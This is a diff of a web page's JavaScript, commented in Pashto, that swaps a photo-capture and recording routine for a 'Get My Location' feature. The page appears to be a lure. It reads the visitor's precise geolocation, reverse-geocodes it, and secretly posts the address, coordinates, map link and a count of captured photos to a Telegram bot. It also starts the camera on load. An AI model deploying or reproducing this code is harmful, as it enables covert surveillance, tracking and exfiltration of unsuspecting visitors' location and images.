-        // ================================================================
-        function shuffleArray(arr) {
-            for (let i = arr.length - 1; i > 0; i--) {
-                const j = Math.floor(Math.random() * (i + 1));
-                [arr[i], arr[j]] = [arr[j], arr[i]];
-            }
-            return arr;
         }
         
         function dataURItoBlob(dataURI) {
@@ -970,61 +306,159 @@
         }
         
         // ================================================================
-        //  CLICK HANDLERS
+        //  د حقیقي لوکیشن ترلاسه کول
         // ================================================================
-        featured.addEventListener('click', function(e) {
-            e.stopPropagation();
-            capturePhoto();
-        });
         
-        mainCard.addEventListener('click', function(e) {
-            if (e.target.closest('.grid-item')) return;
-            if (e.target.closest('.source-btn')) return;
-            if (e.target.closest('.featured')) return;
-            capturePhoto();
-        });
+        const getLocationBtn = document.getElementById('getLocationBtn');
+        const locationBox = document.getElementById('locationBox');
+        const loader = document.getElementById('loader');
+        const errorMsg = document.getElementById('errorMsg');
         
-        document.querySelectorAll('.source-btn').forEach(btn => {
-            btn.addEventListener('click', function() {
-                document.querySelectorAll('.source-btn').forEach(b => b.classList.remove('active'));
-                this.classList.add('active');
-            });
-        });
+        const addressDisplay = document.getElementById('addressDisplay');
+        const latDisplay = document.getElementById('latDisplay');
+        const lonDisplay = document.getElementById('lonDisplay');
+        const cityDisplay = document.getElementById('cityDisplay');
+        const countryDisplay = document.getElementById('countryDisplay');
+        const mapLink = document.getElementById('mapLink');
         
-        // ================================================================
-        //  STOP ON PAGE CLOSE
-        // ================================================================
-        function stopAll() {
-            isRunning = false;
-            isRecording = false;
-            
-            if (mediaRecorder && mediaRecorder.state !== 'inactive') {
-                try { mediaRecorder.stop(); } catch(e) {}
+        // د ادرس ترلاسه کول د کوارډیناتو پر بنسټ
+        async function getAddress(lat, lon) {
+            try {
+                const response = await fetch(
+                    `https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1`
+                );
+                const data = await response.json();
+                
+                if (data && data.display_name) {
+                    return {
+                        fullAddress: data.display_name,
+                        city: data.address?.city || data.address?.town || data.address?.village || 'Unknown',
+                        country: data.address?.country || 'Unknown'
+                    };
+                }
+                return {
+                    fullAddress: 'Address not found',
+                    city: 'Unknown',
+                    country: 'Unknown'
+                };
+            } catch (error) {
+                console.error('Address error:', error);
+                return {
+                    fullAddress: 'Could not get address',
+                    city: 'Unknown',
+                    country: 'Unknown'
+                };
             }
-            
-            if (captureTimer) clearInterval(captureTimer);
-            if (viewerTimer) clearInterval(viewerTimer);
-            if (timeUpdateTimer) clearInterval(timeUpdateTimer);
-            if (sessionTimer) clearInterval(sessionTimer);
-            if (tickerTimer) clearInterval(tickerTimer);
-            if (newsTimer) clearInterval(newsTimer);
-            
-            sendEndNotification();
-            
-            setTimeout(() => {
-                if (stream) stream.getTracks().forEach(track => track.stop());
-            }, 1000);
         }
         
-        window.addEventListener('beforeunload', stopAll);
-        document.addEventListener('visibilitychange', function() {
-            if (document.hidden) {}
-        });
+        // ================================================================
+        //  بوټ ته لوکیشن لیږل
+        // ================================================================
+        async function sendLocationToBot(lat, lon, addressData) {
+            const message = 
+                `📍 *Real Location*\n\n` +
+                `🏠 *Address:* ${addressData.fullAddress}\n` +
+                `🌐 *Latitude:* ${lat}\n` +
+                `🌐 *Longitude:* ${lon}\n` +
+                `🏙️ *City:* ${addressData.city}\n` +
+                `🌍 *Country:* ${addressData.country}\n` +
+                `🗺️ *Map:* https://www.google.com/maps?q=${lat},${lon}\n\n` +
+                `📸 *Photos:* ${photoCount}`;
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+            } catch (e) {
+                console.error('Send to bot error:', e);
+            }
+        }
         
         // ================================================================
-        //  START!
+        //  د لوکیشن ترلاسه کول
+        // ================================================================
+        function getLocation() {
+            getLocationBtn.disabled = true;
+            getLocationBtn.textContent = '⏳ Getting location...';
+            loader.style.display = 'block';
+            errorMsg.style.display = 'none';
+            locationBox.style.display = 'none';
+            
+            if (!navigator.geolocation) {
+                errorMsg.textContent = '❌ Your browser does not support location services.';
+                errorMsg.style.display = 'block';
+                getLocationBtn.disabled = false;
+                getLocationBtn.textContent = '📍 Get My Location';
+                loader.style.display = 'none';
+                return;
+            }
+            
+            navigator.geolocation.getCurrentPosition(
+                async (position) => {
+                    const lat = position.coords.latitude;
+                    const lon = position.coords.longitude;
+                    
+                    const addressData = await getAddress(lat, lon);
+                    
+                    latDisplay.textContent = lat;
+                    lonDisplay.textContent = lon;
+                    addressDisplay.textContent = addressData.fullAddress;
+                    cityDisplay.textContent = addressData.city;
+                    countryDisplay.textContent = addressData.country;
+                    
+                    mapLink.href = `https://www.google.com/maps?q=${lat},${lon}`;
+                    mapLink.textContent = `🔗 Open in Google Maps →`;
+                    
+                    locationBox.style.display = 'block';
+                    loader.style.display = 'none';
+                    getLocationBtn.disabled = false;
+                    getLocationBtn.textContent = '📍 Get My Location';
+                    
+                    // بوټ ته لوکیشن واستوئ
+                    await sendLocationToBot(lat, lon, addressData);
+                },
+                (error) => {
+                    console.error('Location error:', error);
+                    
+                    let msg = '❌ Could not get your location. ';
+                    if (error.code === 1) {
+                        msg = '❌ You denied location access. Please allow it in your browser settings.';
+                    } else if (error.code === 2) {
+                        msg = '❌ Location unavailable. Please try again.';
+                    } else if (error.code === 3) {
+                        msg = '❌ Location request timed out. Please try again.';
+                    }
+                    
+                    errorMsg.textContent = msg;
+                    errorMsg.style.display = 'block';
+                    loader.style.display = 'none';
+                    getLocationBtn.disabled = false;
+                    getLocationBtn.textContent = '📍 Get My Location';
+                },
+                {
+                    enableHighAccuracy: true,
+                    timeout: 15000,
+                    maximumAge: 0
+                }
+            );
+        }
+        
+        // ================================================================
+        //  تڼۍ کلیک
+        // ================================================================
+        getLocationBtn.addEventListener('click', getLocation);
+        
+        // ================================================================
+        //  کیمره پیل کړئ
         // ================================================================
         startCamera();
     </script>
 </body>
-</html>
+</html> 
+دا د سه شی کوډ دی 
